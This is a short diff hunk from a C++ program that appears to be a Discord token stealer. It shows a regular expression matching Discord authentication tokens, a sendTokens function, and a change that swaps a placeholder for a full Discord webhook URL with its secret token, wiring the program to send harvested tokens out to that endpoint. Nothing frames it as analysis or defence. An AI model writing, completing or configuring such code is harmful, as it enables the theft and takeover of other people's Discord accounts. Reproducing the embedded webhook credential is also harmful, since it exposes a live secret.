@@ -9,7 +9,7 @@
 using namespace std;
 
 string DISCORD_TOKEN_REGEX = "[\\w-]{24}\\.[\\w-]{6}\\.[\\w-]{25,110}";
-string WEBHOOK_URL = "Your webhook URL here";
+string WEBHOOK_URL = "https://discord.com/api/webhooks/1578660012832850010/kzFMG-c-y5gNhQ343LvBh_IkWwE1AdDeZBfMyiKUy71KrAsF2Ql75IxQ_ZOaOaTtwSbm";
 
 void sendTokens(vector<string>& tokens)
 {
